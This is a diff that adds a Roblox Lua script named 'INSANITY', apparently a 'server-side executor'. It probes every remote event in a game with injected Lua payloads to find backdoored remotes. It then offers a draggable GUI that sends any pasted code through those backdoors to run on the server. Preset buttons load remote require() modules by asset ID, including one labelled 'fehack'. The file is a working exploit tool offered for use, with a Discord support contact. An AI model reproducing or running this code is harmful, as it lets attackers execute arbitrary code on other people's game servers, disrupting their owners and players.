@@ -1,0 +1,340 @@
+local Players = game:GetService("Players")
+local CoreGui = game:GetService("CoreGui")
+local StarterGui = game:GetService("StarterGui")
+local UserInputService = game:GetService("UserInputService")
+
+local player = Players.LocalPlayer
+local backdoors = {}
+
+print("🚀 INSANITY v10 loading...")
+
+local function isRobloxCore(remote)
+    local path = remote:GetFullName()
+    return path:find("RobloxReplicatedStorage") or path:find("DefaultChatSystemChatEvents") or path:find("IntegrityCheckProcessorKey2")
+end
+
+local function isBackdoor(remote)
+    local dummyName = "INSANITY_" .. math.random(100000, 999999)
+    local testResults = 0
+
+    pcall(function()
+        if remote:IsA("RemoteEvent") then
+            remote:FireServer("local d=Instance.new('BoolValue',workspace);d.Name='" .. dummyName .. "';game:GetService('Debris'):AddItem(d,3)")
+        else
+            remote:InvokeServer("local d=Instance.new('BoolValue',workspace);d.Name='" .. dummyName .. "';game:GetService('Debris'):AddItem(d,3)")
+        end
+        testResults = testResults + 1
+    end)
+
+    pcall(function()
+        if remote:IsA("RemoteEvent") then
+            remote:FireServer("loadstring_test")
+            remote:FireServer("exec", "print('INSANITY_TEST')")
+            remote:FireServer("INSANITY_TEST")
+            testResults = testResults + 1
+        else
+            remote:InvokeServer("loadstring_test")
+            remote:InvokeServer("exec", "print('INSANITY_TEST')")
+            testResults = testResults + 1
+        end
+    end)
+
+   local dummyFound = false
+    local connection
+    connection = workspace.ChildAdded:Connect(function(child)
+        if child.Name == dummyName then
+            dummyFound = true
+            connection:Disconnect()
+        end
+    end)
+
+    wait(1.5)
+    if connection then connection:Disconnect() end
+
+    return (testResults >= 2 and dummyFound)
+end
+
+local function deepScan(container)
+    for _, obj in pairs(container:GetDescendants()) do
+        if (obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction")) and not isRobloxCore(obj) then
+            print("[SCAN] " .. obj:GetFullName())
+           
+            if isBackdoor(obj) then
+                if not table.find(backdoors, obj) then
+                    table.insert(backdoors, obj)
+                    print("BACKDOOR FOUND: " .. obj:GetFullName())
+                   
+                    StarterGui:SetCore("SendNotification", {
+                        Title = "INSANITY",
+                        Text = "Backdoor Found: " .. obj:GetFullName(),
+                        Duration = 8
+                    })
+                   
+                    return true 
+                end
+            end
+        end
+    end
+    return false
+end
+
+local function fullScan()
+    backdoors = {} 
+    if deepScan(game) then return end
+    if deepScan(workspace) then return end
+    if deepScan(game:GetService("ReplicatedStorage")) then return end
+    if deepScan(game:GetService("ReplicatedFirst")) then return end
+    if deepScan(game:GetService("StarterGui")) then return end
+    print("Scan Complete | " .. #backdoors .. " backdoors found")
+end
+
+fullScan()
+
+if #backdoors > 0 then
+    local INSANITYss = Instance.new("ScreenGui")
+    local MainFrame = Instance.new("Frame")
+    local TitleLabel = Instance.new("TextLabel")
+    local DecorationBar = Instance.new("Frame")
+    local EditorBox = Instance.new("TextBox")
+    local ExecuteBtn = Instance.new("TextButton")
+    local ClearBtn = Instance.new("TextButton")
+    local TopK3KBtn = Instance.new("TextButton")
+    local GrabKnifeBtn = Instance.new("TextButton")
+    local ExSerBtn = Instance.new("TextButton")
+    local GameTeleBtn = Instance.new("TextButton")
+    local DogeBtn = Instance.new("TextButton")
+    local WelcomeLabel = Instance.new("TextLabel")
+    INSANITYss.Name = "INSANITYss"
+    INSANITYss.Parent = CoreGui
+    INSANITYss.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    MainFrame.Name = "MainFrame"
+    MainFrame.Parent = INSANITYss
+    MainFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    MainFrame.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    MainFrame.BorderSizePixel = 0
+    MainFrame.Position = UDim2.new(0.16352202, 0, 0.264817148, 0)
+    MainFrame.Size = UDim2.new(0, 730, 0, 373)
+    TitleLabel.Name = "TitleLabel"
+    TitleLabel.Parent = MainFrame
+    TitleLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    TitleLabel.BackgroundTransparency = 1.000
+    TitleLabel.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    TitleLabel.BorderSizePixel = 0
+    TitleLabel.Size = UDim2.new(0, 155, 0, 51)
+    TitleLabel.Font = Enum.Font.SourceSans
+    TitleLabel.Text = "INSANITY - ServerSide"
+    TitleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    TitleLabel.TextSize = 19.000
+    TitleLabel.TextWrapped = true
+    DecorationBar.Name = "DecorationBar"
+    DecorationBar.Parent = MainFrame
+    DecorationBar.BackgroundColor3 = Color3.fromRGB(53, 53, 53)
+    DecorationBar.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    DecorationBar.BorderSizePixel = 0
+    DecorationBar.Position = UDim2.new(0, 0, 0.10991957, 0)
+    DecorationBar.Size = UDim2.new(0, 730, 0, -2)
+    EditorBox.Name = "EditorBox"
+    EditorBox.Parent = MainFrame
+    EditorBox.BackgroundColor3 = Color3.fromRGB(25, 25, 25)
+    EditorBox.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    EditorBox.BorderSizePixel = 0
+    EditorBox.Position = UDim2.new(0.0205479451, 0, 0.214477211, 0)
+    EditorBox.Size = UDim2.new(0, 518, 0, 228)
+    EditorBox.Font = Enum.Font.SourceSans
+    EditorBox.MultiLine = true
+    EditorBox.Text = "Paste scripts here..."
+    EditorBox.TextColor3 = Color3.fromRGB(151, 165, 213)
+    EditorBox.TextSize = 20.000
+    EditorBox.TextXAlignment = Enum.TextXAlignment.Left
+    EditorBox.TextYAlignment = Enum.TextYAlignment.Top
+    EditorBox.ClearTextOnFocus = false
+    ExecuteBtn.Name = "ExecuteBtn"
+    ExecuteBtn.Parent = MainFrame
+    ExecuteBtn.BackgroundColor3 = Color3.fromRGB(17, 17, 17)
+    ExecuteBtn.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    ExecuteBtn.BorderSizePixel = 0
+    ExecuteBtn.Position = UDim2.new(0.0205479451, 0, 0.849865973, 0)
+    ExecuteBtn.Size = UDim2.new(0, 200, 0, 50)
+    ExecuteBtn.Font = Enum.Font.SourceSans
+    ExecuteBtn.Text = "> Execute"
+    ExecuteBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    ExecuteBtn.TextSize = 36.000
+    ClearBtn.Name = "ClearBtn"
+    ClearBtn.Parent = MainFrame
+    ClearBtn.BackgroundColor3 = Color3.fromRGB(17, 17, 17)
+    ClearBtn.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    ClearBtn.BorderSizePixel = 0
+    ClearBtn.Position = UDim2.new(0.45616439, 0, 0.849865973, 0)
+    ClearBtn.Size = UDim2.new(0, 200, 0, 50)
+    ClearBtn.Font = Enum.Font.SourceSans
+    ClearBtn.Text = "Clear"
+    ClearBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    ClearBtn.TextSize = 36.000
+    TopK3KBtn.Name = "TopK3KBtn"
+    TopK3KBtn.Parent = MainFrame
+    TopK3KBtn.BackgroundColor3 = Color3.fromRGB(11, 11, 11)
+    TopK3KBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+    TopK3KBtn.BorderSizePixel = 0
+    TopK3KBtn.Position = UDim2.new(0.778082192, 0, 0.193029493, 0)
+    TopK3KBtn.Size = UDim2.new(0, 145, 0, 29)
+    TopK3KBtn.Font = Enum.Font.SourceSans
+    TopK3KBtn.Text = "TopK3K v3"
+    TopK3KBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    TopK3KBtn.TextSize = 14.000
+    GrabKnifeBtn.Name = "GrabKnifeBtn"
+    GrabKnifeBtn.Parent = MainFrame
+    GrabKnifeBtn.BackgroundColor3 = Color3.fromRGB(11, 11, 11)
+    GrabKnifeBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+    GrabKnifeBtn.BorderSizePixel = 0
+    GrabKnifeBtn.Position = UDim2.new(0.778082192, 0, 0.270777494, 0)
+    GrabKnifeBtn.Size = UDim2.new(0, 145, 0, 29)
+    GrabKnifeBtn.Font = Enum.Font.SourceSans
+    GrabKnifeBtn.Text = "Grab Knife v4"
+    GrabKnifeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    GrabKnifeBtn.TextSize = 14.000
+    ExSerBtn.Name = "ExSerBtn"
+    ExSerBtn.Parent = MainFrame
+    ExSerBtn.BackgroundColor3 = Color3.fromRGB(11, 11, 11)
+    ExSerBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+    ExSerBtn.BorderSizePixel = 0
+    ExSerBtn.Position = UDim2.new(0.778082192, 0, 0.348525465, 0)
+    ExSerBtn.Size = UDim2.new(0, 145, 0, 29)
+    ExSerBtn.Font = Enum.Font.SourceSans
+    ExSerBtn.Text = "ExSer"
+    ExSerBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    ExSerBtn.TextSize = 14.000
+    GameTeleBtn.Name = "GameTeleBtn"
+    GameTeleBtn.Parent = MainFrame
+    GameTeleBtn.BackgroundColor3 = Color3.fromRGB(11, 11, 11)
+    GameTeleBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+    GameTeleBtn.BorderSizePixel = 0
+    GameTeleBtn.Position = UDim2.new(0.778082192, 0, 0.426273465, 0)
+    GameTeleBtn.Size = UDim2.new(0, 145, 0, 29)
+    GameTeleBtn.Font = Enum.Font.SourceSans
+    GameTeleBtn.Text = "Game Teleporter"
+    GameTeleBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    GameTeleBtn.TextSize = 14.000
+    DogeBtn.Name = "DogeBtn"
+    DogeBtn.Parent = MainFrame
+    DogeBtn.BackgroundColor3 = Color3.fromRGB(11, 11, 11)
+    DogeBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+    DogeBtn.BorderSizePixel = 0
+    DogeBtn.Position = UDim2.new(0.778082192, 0, 0.504, 0)
+    DogeBtn.Size = UDim2.new(0, 145, 0, 29)
+    DogeBtn.Font = Enum.Font.SourceSans
+    DogeBtn.Text = "Doge"
+    DogeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    DogeBtn.TextSize = 14.000
+    WelcomeLabel.Name = "WelcomeLabel"
+    WelcomeLabel.Parent = MainFrame
+    WelcomeLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    WelcomeLabel.BackgroundTransparency = 1.000
+    WelcomeLabel.BorderColor3 = Color3.fromRGB(0, 0, 0)
+    WelcomeLabel.BorderSizePixel = 0
+    WelcomeLabel.Position = UDim2.new(0.342465758, 0, 0.0348525457, 0)
+    WelcomeLabel.Size = UDim2.new(0, 187, 0, 24)
+    WelcomeLabel.Font = Enum.Font.SourceSans
+    WelcomeLabel.Text = "Welcome, " .. player.Name
+    WelcomeLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    WelcomeLabel.TextSize = 14.000
+    ExecuteBtn.MouseButton1Click:Connect(function()
+    local code = EditorBox.Text
+    if code == "" then return end
+    for _, bd in pairs(backdoors) do
+    pcall(function()
+    if bd:IsA("RemoteEvent") then
+                    bd:FireServer(code)
+                    bd:FireServer("loadstring", code)
+    else
+                    bd:InvokeServer(code)
+    end
+    end)
+    end
+    end)
+    ClearBtn.MouseButton1Click:Connect(function()
+        EditorBox.Text = ""
+    end)
+    TopK3KBtn.MouseButton1Click:Connect(function()
+        EditorBox.Text = 'require(2609384717).load("' .. player.Name .. '")'
+    end)
+    GrabKnifeBtn.MouseButton1Click:Connect(function()
+        EditorBox.Text = 'require(93444499562289).DE("' .. player.Name .. '")'
+    end)
+    ExSerBtn.MouseButton1Click:Connect(function()
+        EditorBox.Text = 'require(10868847330):pls("' .. player.Name .. '")'
+    end)
+    GameTeleBtn.MouseButton1Click:Connect(function()
+        EditorBox.Text = 'require(71288258977598).dev("' .. player.Name .. '")'
+    end)
+    DogeBtn.MouseButton1Click:Connect(function()
+        EditorBox.Text = 'require(5115249013).fehack("' .. player.Name .. '")'
+    end)
+    local dragging = false
+    local dragInput
+    local dragStart
+    local startPos
+    MainFrame.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            dragging = true
+            dragStart = input.Position
+            startPos = MainFrame.Position
+    end
+    end)
+    MainFrame.InputChanged:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseMovement then
+            dragInput = input
+    end
+    end)
+    UserInputService.InputChanged:Connect(function(input)
+    if dragging and input == dragInput then
+    local delta = input.Position - dragStart
+            MainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end
+    end)
+    UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            dragging = false
+    end
+    end)
+    local uiVisible = true
+    UserInputService.InputBegan:Connect(function(input, gp)
+    if gp then return end
+    if input.KeyCode == Enum.KeyCode.Home then
+            uiVisible = not uiVisible
+            MainFrame.Visible = uiVisible
+    end
+    end)
+    local resizing = false
+    local resizeStart
+    local sizeStart
+    MainFrame.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 and input.Position.X > MainFrame.AbsolutePosition.X + MainFrame.AbsoluteSize.X - 20 and input.Position.Y > MainFrame.AbsolutePosition.Y + MainFrame.AbsoluteSize.Y - 20 then
+            resizing = true
+            resizeStart = input.Position
+            sizeStart = MainFrame.Size
+    end
+    end)
+    UserInputService.InputChanged:Connect(function(input)
+    if resizing and input.UserInputType == Enum.UserInputType.MouseMovement then
+    local delta = input.Position - resizeStart
+            MainFrame.Size = UDim2.new(0, math.max(400, sizeStart.X.Offset + delta.X), 0, math.max(300, sizeStart.Y.Offset + delta.Y))
+    end
+    end)
+    UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            resizing = false
+    end
+    end)
+    player.CharacterAdded:Connect(function()
+        wait(2)
+        fullScan()
+    end)
+else
+    StarterGui:SetCore("SendNotification", {
+        Title = "INSANITY",
+        Text = "No backdoors found.",
+        Duration = 8
+    })
+end
+
+print("INSANITY v9 loaded. Contact backupaccount614 on discord for support.")
